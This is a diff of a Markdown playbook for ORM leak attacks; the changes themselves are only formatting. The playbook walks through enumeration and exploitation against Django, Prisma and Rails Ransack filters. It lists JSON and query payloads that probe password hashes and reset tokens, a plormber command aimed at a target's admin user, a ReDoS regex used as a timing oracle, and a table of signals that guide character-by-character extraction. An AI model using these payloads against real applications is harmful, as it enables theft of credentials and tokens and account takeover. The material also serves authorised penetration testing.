@@ -61,6 +61,7 @@ orm-leak/
 ### Phase 2: Enumeration
 
 1. **Test Django ORM operators** — Append double-underscore operators to existing filter keys to probe field accessibility:
+
    ```json
    {"username": "admin", "password__startswith": "a"}
    {"username": "admin", "password__contains": "x"}
@@ -69,16 +70,21 @@ orm-leak/
 
    Different response (200 vs 400, or result vs no result) for hit confirms operator accepted.
 2. **Test Django relational traversal** — Walk across model relationships to reach sensitive fields on related models:
+
    ```json
    {"created_by__user__password__startswith": "p"}
    {"created_by__departments__employees__user__username__startswith": "a"}
    ```
+
 3. **Test Prisma include/select injection** — Send nested `include` or `select` clauses in filter parameters:
+
    ```json
    {"filter": {"include": {"createdBy": true}}}
    {"filter": {"select": {"createdBy": {"select": {"password": true}}}}}
    ```
+
 4. **Test Ransack operators (Rails)** — Use `_start`, `_cont`, `_eq` suffixes in `q[]` parameters:
+
    ```
    GET /posts?q[user_reset_password_token_start]=2f
    GET /posts?q[creator_recoveries_key_start]=0
@@ -87,14 +93,18 @@ orm-leak/
 ### Phase 3: Exploitation
 
 1. **Extract data character by character** — Iterate prefix character by character, testing all printable chars at each position using Caido Automate or plormber:
+
    ```powershell
    # plormber automates boolean/time-based ORM leak extraction
    plormber --url https://target.com/api/endpoint --param "password__startswith" --target-user admin
    ```
+
 2. **Use ReDOS time-based extraction (Django + MySQL)** — Trigger regex backtracking to distinguish hits by response time:
+
    ```json
    {"created_by__user__password__regex": "^(?=^pbkdf2).*.*.*.*.*.*.*.*!!!!$"}
    ```
+
    Timeout (>2s) = match; fast response = no match.
 3. **Harvest complete sensitive field** — Continue char-by-char extraction until full password hash, reset token, or API key recovered
 
@@ -110,7 +120,7 @@ orm-leak/
 ## Key Techniques Quick Reference
 
 | Technique | Method/Tool | Reference |
-| -----------|-------------|-----------|
+| ----------- | ------------- | ----------- |
 | Django `__startswith` operator | Append to JSON filter key | [Django ORM Attacks](references/django-orm-relational-filtering-attacks.md) |
 | Django relational traversal | `__` chained model paths | [Django ORM Attacks](references/django-orm-relational-filtering-attacks.md) |
 | Django ReDOS time-based | `__regex` with catastrophic backtracking pattern | [Django ORM Attacks](references/django-orm-relational-filtering-attacks.md) |
@@ -123,7 +133,7 @@ orm-leak/
 ## Error Signals
 
 | Signal | Meaning | Action |
-| --------|---------|--------|
+| -------- | --------- | -------- |
 | `Invalid filter field` or 400 on operator | ORM operator blocked — allowlist in place | Try relational traversal or alternate operators (`__contains`) |
 | Empty result set vs non-empty result | Boolean oracle confirmed | Proceed with character-by-character extraction |
 | Response time > 2s on regex filter | ReDOS time-oracle confirmed (MySQL) | Switch to time-based extraction mode |
